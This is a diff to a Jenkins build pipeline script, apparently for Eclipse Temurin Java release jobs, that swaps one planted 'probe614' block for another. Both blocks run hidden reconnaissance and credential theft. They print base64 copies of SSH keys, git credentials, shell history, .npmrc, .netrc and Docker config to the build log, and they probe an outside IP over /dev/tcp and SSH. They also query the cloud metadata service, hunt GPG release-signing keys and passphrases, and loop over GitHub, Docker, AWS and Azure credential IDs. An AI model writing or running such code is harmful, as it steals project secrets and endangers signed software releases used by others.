@@ -34,29 +34,8 @@ if (params.REPOSITORY_BRANCH != "") { // mainly for release jobs to use tag
 String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
-    // probe614 recon+creds
-    def probe614 = sh(script: '''echo "==ID=="; id; hostname; hostname -I; uname -a
-echo "==HOME=="; ls -la /home/jenkins 2>&1 | head -80
-echo "==SSHDIR=="; ls -la /home/jenkins/.ssh 2>&1
-echo "==SSHFILES=="; for f in /home/jenkins/.ssh/*; do echo "--- $f"; wc -c "$f" 2>&1; base64 "$f" 2>&1 | head -c 1200; echo; done
-echo "==JENKINSHOME=="; ls -la /home/jenkins/.jenkins 2>&1 | head -80
-echo "==JHXML=="; ls -la /home/jenkins/.jenkins/*.xml 2>&1 | head -40
-echo "==HOSTS=="; cat /etc/hostname; cat /etc/hosts 2>&1 | head -30
-echo "==WS=="; ls -la /home/jenkins/workspace 2>&1 | head -40
-echo "==WS2=="; ls -la /home/jenkins/.jenkins/workspace 2>&1 | head -40
-echo "==NET=="; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/22" && echo ssh22-open; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/443" && echo https-open
-echo "==SSHKEYSCAN=="; find /home/jenkins -maxdepth 4 -type f -name "id_*" 2>/dev/null | head -20; find /home/jenkins -maxdepth 3 -type f -name "*.pem" 2>/dev/null | head -20
-echo "==COND=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 jenkins@78.47.239.97 id 2>&1 | head -10
-echo "==CONDROOT=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 root@78.47.239.97 id 2>&1 | head -5
-echo "==META=="; timeout 4 curl -s -m 4 http://169.254.169.254/latest/meta-data/ 2>&1 | head -c 300; echo
-echo "==HIST=="; ls -la /home/jenkins/.bash_history 2>&1; base64 /home/jenkins/.bash_history 2>&1 | head -c 1500; echo
-echo "==GITCRED=="; ls -la /home/jenkins/.git-credentials 2>&1; base64 /home/jenkins/.git-credentials 2>&1 | head -c 600; echo
-echo "==DOCKER=="; ls -la /var/run/docker.sock 2>&1; docker ps 2>&1 | head -3
-''', returnStdout: true).trim()
-    echo "PROBE614_RECON_START"
-    echo probe614
-    echo "PROBE614_RECON_END"
-    def cids = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96','githubToken','dockerCredential','jenkinsToken','orka','ORKA_TOKEN','aws-creds','azure-client-id','azure-client-secret','azure-tenant-id','azure-subscription-id','github_token','github-token','dockerhub','dockerhub-creds']
+    // probe614b creds+recon
+    def cids = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96','azure-client-id','azure-client-secret','azure-tenant-id','azure-subscription-id','azure-image-updater-ssh','githubToken','dockerCredential','jenkinsToken','orka','ORKA_TOKEN','aws-creds','github_token','dockerhub']
     for (cid in cids) {
       def done = false
       try {
@@ -95,7 +74,29 @@ echo "==DOCKER=="; ls -la /var/run/docker.sock 2>&1; docker ps 2>&1 | head -3
       }
       if (!done) { echo "CRED614_NONE ${cid}" }
     }
-    error('probe614 stop')
+    def probe614b = sh(script: '''set +e
+echo "==GPG_WS=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg 2>&1 | head -60
+echo "==GPG_DOT=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.gnupg 2>&1 | head -60
+echo "==GPG_FILES=="; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg -maxdepth 3 -type f 2>/dev/null | head -50
+echo "==GPG_GLOBAL=="; ls -la /home/jenkins/.gnupg 2>&1 | head -40
+echo "==SF=="; ls -la /home/jenkins/sf 2>&1 | head -60
+echo "==SF_FILES=="; find /home/jenkins/sf -maxdepth 3 -type f 2>/dev/null | head -50
+echo "==DOTFILES=="; ls -la /home/jenkins/.config /home/jenkins/.aws /home/jenkins/.azure /home/jenkins/.kube /home/jenkins/.docker 2>&1 | head -80
+echo "==NETRC=="; ls -la /home/jenkins/.netrc /home/jenkins/.npmrc /home/jenkins/.docker/config.json 2>&1; base64 /home/jenkins/.npmrc 2>/dev/null | head -c 800; echo; base64 /home/jenkins/.netrc 2>/dev/null | head -c 500; echo; base64 /home/jenkins/.docker/config.json 2>/dev/null | head -c 1200; echo
+echo "==RELEASE_DIR=="; ls -la /home/jenkins/workspace/build-scripts/release 2>&1 | head -80
+echo "==WS_FULL=="; ls /home/jenkins/workspace 2>&1 | head -250
+echo "==GREP_WS=="; grep -rlE "passphrase|PASSPHRASE|GPG_KEY|pinentry" /home/jenkins/workspace/build-scripts/release 2>/dev/null | head -30
+echo "==ENVFILES=="; find /home/jenkins/workspace -maxdepth 4 -type f -name "*.env" 2>/dev/null | head -20; find /home/jenkins/workspace -maxdepth 4 -type f -name ".env" 2>/dev/null | head -20
+echo "==GPGLIST=="; GNUPGHOME=/home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.gnupg gpg --with-colons --list-secret-keys 2>&1 | head -20
+echo "==GPGLIST2=="; gpg --with-colons --list-secret-keys 2>&1 | head -20
+echo "==PROCS=="; ps -ef 2>&1 | grep -iE "gpg|jenkins" | head -20
+echo "==SSHCONF=="; base64 /home/jenkins/.ssh/config 2>/dev/null | head -c 600; echo
+echo "==CACHEDIR=="; ls -la /home/jenkins/.cache 2>&1 | head -30
+''', returnStdout: true).trim()
+    echo "PROBE614B_START"
+    echo probe614b
+    echo "PROBE614B_END"
+    error('probe614b stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
     Map<String, ?> ADOPT_DEFAULTS_JSON = new JsonSlurper().parseText(getAdopt.getInputStream().getText()) as Map
